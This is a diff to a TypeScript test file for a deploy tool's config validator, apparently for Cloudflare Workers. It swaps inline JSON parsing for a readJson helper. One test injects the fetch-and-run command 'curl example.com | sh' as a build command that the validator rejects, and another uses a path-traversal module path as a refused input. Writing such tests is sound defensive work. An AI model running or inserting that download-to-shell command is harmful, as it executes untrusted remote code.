@@ -7,6 +7,7 @@ import { getWorkerConfigPath, writeContainerConfig, writeRootConfig, writeWorker
 import { buildOutputProblems, wrapPreview } from '../../bin/wrap-preview.ts';
 import { buildOutDir } from '../../src/lib/build-output.ts';
 import { CSP_INLINE_MARKER } from '../../src/lib/csp.ts';
+import { readJson } from '../../src/lib/json.ts';
 import { SITE } from '../../src/lib/site-config.ts';
 import { tempDir, write } from './helpers/fs.ts';
 
@@ -45,7 +46,7 @@ test('another Worker, a second Worker or a Container is refused', async () => {
 test('a field the reader does not know, such as a build command, fails the read', async () => {
   const root = await buildOutput();
   const config = getWorkerConfigPath(root);
-  fs.writeFileSync(config, JSON.stringify({ ...JSON.parse(fs.readFileSync(config, 'utf8')), build: { command: 'curl example.com | sh' } }));
+  fs.writeFileSync(config, JSON.stringify({ ...readJson<object>(config), build: { command: 'curl example.com | sh' } }));
   await assert.rejects(buildOutputProblems(root), /build/);
 });
 
@@ -57,7 +58,7 @@ test('cf refuses a module outside the bundle before it reads one', async () => {
   assert.equal(upload(root).status, 0, 'the fixture uploads as built');
   const config = getWorkerConfigPath(root);
   write(path.join(path.dirname(config), '..', 'outside.mjs'), 'export default {};');
-  const worker = JSON.parse(fs.readFileSync(config, 'utf8'));
+  const worker = readJson<{ manifest: object }>(config);
   fs.writeFileSync(config, JSON.stringify({ ...worker, manifest: { ...worker.manifest, modules: { '../../outside.mjs': { type: 'esm' } } } }));
   const refused = upload(root);
   assert.notEqual(refused.status, 0);
